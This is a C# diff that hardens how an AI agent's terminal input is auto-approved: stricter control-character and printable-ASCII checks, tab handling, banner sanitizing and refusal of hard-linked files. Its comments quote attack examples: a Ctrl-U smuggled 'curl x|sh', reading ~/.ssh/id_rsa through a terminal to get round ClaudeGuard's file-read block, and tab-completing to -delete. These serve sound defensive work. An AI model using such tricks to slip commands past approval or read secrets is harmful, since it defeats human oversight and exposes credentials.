@@ -155,6 +155,8 @@ public static class McpHelpers
     /// <summary>
     /// 클라우드 Os 와 SSH 배너 판별(SshServerOs)을 함께 본다. 어느 쪽이든 Windows 면 sh 가 아님(승인),
     /// 둘 다 모르면 승인, 클라우드 Os 가 있거나 배너가 unix 면 sh 로 본다.
+    /// 배너는 새 토큰(SshServerOs.Unix = "unix-sh")만 인정한다 — 예전 버전이 Bitvise 등 비 OpenSSH 서버까지 넓게 저장한 "unix" 는
+    /// 다음 접속에서 다시 판정될 때까지 sh 로 보지 않는다 (자동 승인 안 함).
     /// </summary>
     public static bool ShellNotKnownSh(string? os, string? bannerOs)
     {
@@ -204,28 +206,34 @@ public static class McpHelpers
     }
 
     /// <summary>
-    /// 터미널 입력에 제어 문자가 있는가 (탭 제외 C0, DEL, C1). Ctrl-U(\x15)·DEL·ESC 시퀀스 등은 화면의 줄을 지우거나 바꿔
+    /// 터미널 입력에 제어 문자가 있는가 (C0, DEL, C1; 탭은 tabIsControl 일 때만). Ctrl-U(\x15)·DEL·ESC 시퀀스 등은 화면의 줄을 지우거나 바꿔
     /// 읽기 전용으로 판정한 글자와 실제로 실행되는 명령을 다르게 만들 수 있다 — 자동 승인 대상에서 뺀다.
+    /// 탭도 대화형 셸(bash·zsh)에서는 자동 완성이라 `find … -del&lt;TAB&gt;` 가 `-delete` 로 바뀐다 — 터미널 입력 경로는 tabIsControl: true
     /// </summary>
-    public static bool HasControlChars(string text)
+    public static bool HasControlChars(string text, bool tabIsControl = false)
     {
         foreach (var ch in text)
-            if (ch < 0x20 && ch != '\t' || ch is >= '\x7f' and <= '\x9f') return true;
+            if (ch < 0x20 && (ch != '\t' || tabIsControl) || ch is >= '\x7f' and <= '\x9f') return true;
         return false;
     }
 
     /// <summary>
     /// 승인 창 표시용: 보이지 않는 제어 문자를 \xNN 으로 드러낸다 (줄바꿈 \n·\r\n 과 탭은 그대로, 단독 \r 은 \r 로 표시).
+    /// showTabs 이면 탭도 \t 로 드러낸다 (send_to_terminal 의 감사 로그 — 탭은 셸 자동 완성이 된다).
     /// 폭 없는 문자·양방향 제어·줄/문단 구분자(IsInvisibleFormatChar)도 \u{XXXX} 로 보인다. 이모지 시퀀스 안의 ZWJ 는 그대로 둔다.
     /// </summary>
-    public static string VisibleControlChars(string text)
+    public static string VisibleControlChars(string text) => VisibleControlChars(text, showTabs: false);   // 메서드 그룹(Select(VisibleControlChars))으로도 쓰이므로 선택 인자 대신 오버로드
+
+    /// <inheritdoc cref="VisibleControlChars(string)"/>
+    public static string VisibleControlChars(string text, bool showTabs)
     {
         var sb = new System.Text.StringBuilder(text.Length);
         for (var i = 0; i < text.Length; i++)
         {
             var ch = text[i];
             if (ch == '\r' && i + 1 < text.Length && text[i + 1] == '\n') continue;   // \r\n → \n
-            if (ch is '\n' or '\t') sb.Append(ch);
+            if (ch == '\t' && showTabs) sb.Append("\\t");
+            else if (ch is '\n' or '\t') sb.Append(ch);
             else if (ch == '\r') sb.Append("\\r");
             else if (ch < 0x20 || ch is >= '\x7f' and <= '\x9f') sb.Append("\\x").Append(((int)ch).ToString("x2", CultureInfo.InvariantCulture));
             else if (IsInvisibleFormatChar(text, i))
@@ -305,13 +313,46 @@ public static class McpHelpers
     ///  - ReadOnlyCommands 가 읽기 전용으로 본다 (허용 목록 방식, 애매하면 아님)
     ///  - 로컬 터미널(이 PC 의 PowerShell)이 아니다 — gc ~\.ssh\id_rsa 같은 읽기 명령으로 이 PC 의 비밀 파일을 화면에 띄워
     ///    read_terminal 로 읽으면 ClaudeGuard 의 파일 읽기 차단을 우회하게 된다
-    ///  - 제어 문자(탭 제외)가 없다 — "ls \x15curl x|sh" 처럼 Ctrl-U 로 줄을 지우고 다른 명령으로 바꿀 수 있다
+    ///  - 인쇄 가능한 ASCII(0x20~0x7E)뿐이다(끝의 줄바꿈 하나만 예외) — "ls \x15curl x|sh" 처럼 Ctrl-U 로 줄을 지우고 다른 명령으로 바꿀 수 있고, 탭은 셸 자동 완성이 되며,
+    ///    비ASCII 바이트는 readline convert-meta 로 M-. 같은 편집 명령이 될 수 있다
     ///  - OS 가 Windows 로 보이거나 OS 를 모르는 SSH 대상이 아니다 (windowsHost — 호출부는 ShellNotKnownSh 로 넘김) —
     ///    셸이 cmd/PowerShell 일 수 있어 sh 기준 판정이 맞지 않는다
     /// </summary>
     public static bool CanAutoApproveTerminalInput(bool settingOn, string text, bool pressEnter, bool atPrompt, Func<string, bool> isReadOnly,
-        bool localTerminal = false, bool windowsHost = false) =>
-        settingOn && !localTerminal && !windowsHost && atPrompt && pressEnter && text.Trim().Length > 0 && !HasControlChars(text) && isReadOnly(text);
+        bool localTerminal = false, bool windowsHost = false)
+    {
+        if (!settingOn || localTerminal || windowsHost || !atPrompt || !pressEnter) return false;
+        // 끝의 줄바꿈 하나는 Enter 와 같으니 떼고 본다 (그 안에 줄바꿈이 더 있으면 여러 줄이라 아래 검사에서 걸린다)
+        var line = StripOneTrailingNewline(text);
+        return line.Trim().Length > 0 && IsPrintableAscii(line) && isReadOnly(line);
+    }
+
+    /// <summary>
+    /// 끝의 줄바꿈 하나(\r\n 또는 \n)를 뗀다. 자동 승인 경로는 판정한 줄(이걸 뗀 것)만 보내고 Enter 는 한 번(\r)만 눌러야 한다 —
+    /// 원문 + \r 을 그대로 보내면 끝 줄바꿈이 Enter 한 번을 더 눌러, 판정하지 않은 빈 줄 실행(프롬프트 안 이전 입력 재실행 등)이 된다
+    /// </summary>
+    public static string StripOneTrailingNewline(string text) =>
+        text.EndsWith("\r\n", StringComparison.Ordinal) ? text[..^2] : text.EndsWith('\n') ? text[..^1] : text;
+
+    /// <summary>
+    /// 인쇄 가능한 ASCII(0x20~0x7E)만으로 이뤄졌는가 (탭·제어 문자·비ASCII 불가). send_to_terminal 자동 승인용 —
+    /// 비ASCII 글자(예: U+012E)는 C 로캘 readline 의 convert-meta 로 M-. 같은 편집 명령 바이트가 되어, 보이는 글자와 실제 입력이 달라질 수 있다
+    /// </summary>
+    public static bool IsPrintableAscii(string text)
+    {
+        foreach (var ch in text)
+            if (ch is < ' ' or > '~') return false;
+        return true;
+    }
+
+    /// <summary>test_connection 의 SSH 배너 표시용: 80자로 자르고 인쇄 가능한 ASCII(0x20~0x7E) 외에는 ? 로 바꾼다</summary>
+    public static string SanitizeBanner(string banner, int max = 80)
+    {
+        var s = banner.Length > max ? banner[..max] : banner;
+        var sb = new System.Text.StringBuilder(s.Length);
+        foreach (var ch in s) sb.Append(ch is >= ' ' and <= '~' ? ch : '?');
+        return sb.ToString();
+    }
 
     /// <summary>앞부분에 NUL 이 있거나 제어 문자가 많으면 바이너리로 본다</summary>
     public static bool LooksBinary(ReadOnlySpan<byte> data)
@@ -475,6 +516,39 @@ public static class McpHelpers
                 ? UploadHandleCheck(FinalPathOfHandle(h), info.NumberOfLinks, (info.FileAttributes & 0x10 /* DIRECTORY */) != 0, dataDir, rootDir)
                 : "업로드할 파일 정보를 확인할 수 없습니다.";
             if (why != null) throw new InvalidOperationException(why);
+            return new FileStream(h, FileAccess.Read);
+        }
+        catch
+        {
+            h.Dispose();
+            throw;
+        }
+    }
+
+    /// <summary>하드 링크가 여러 개인 파일을 읽으려 할 때 (OpenReadNoHardLinks)</summary>
+    internal sealed class HardLinkedFileException(string path, uint links)
+        : InvalidOperationException($"하드 링크가 {links}개인 파일입니다: {path}");
+
+    /// <summary>
+    /// 읽을 파일을 열고 그 '열린 핸들' 로 하드 링크 수를 확인한다 (UploadHandleCheck 와 같은 이유 — 하드 링크는 최종 경로가 링크 자신의 경로로 나와
+    /// ~/.ssh/id_rsa 같은 원본을 알아볼 수 없다). 폴더면 · 링크가 2개 이상이면 거부 (HardLinkedFileException · InvalidOperationException).
+    /// 열지 못하면 IOException. 삭제·쓰기 공유 없이 열어 읽는 동안 바뀌지 않게 한다
+    /// </summary>
+    internal static FileStream OpenReadNoHardLinks(string path)
+    {
+        var h = CreateFileW(path, 0x80000000 /* GENERIC_READ */, 1 /* FILE_SHARE_READ */, IntPtr.Zero, 3 /* OPEN_EXISTING */,
+            0x08000000 /* FILE_FLAG_SEQUENTIAL_SCAN */, IntPtr.Zero);
+        if (h.IsInvalid)
+        {
+            var err = System.Runtime.InteropServices.Marshal.GetLastWin32Error();
+            h.Dispose();
+            throw new IOException(new System.ComponentModel.Win32Exception(err).Message);
+        }
+        try
+        {
+            if (!GetFileInformationByHandle(h, out var info)) throw new IOException("file information unavailable");
+            if ((info.FileAttributes & 0x10 /* DIRECTORY */) != 0) throw new InvalidOperationException("폴더입니다: " + path);
+            if (info.NumberOfLinks > 1) throw new HardLinkedFileException(path, info.NumberOfLinks);
             return new FileStream(h, FileAccess.Read);
         }
         catch
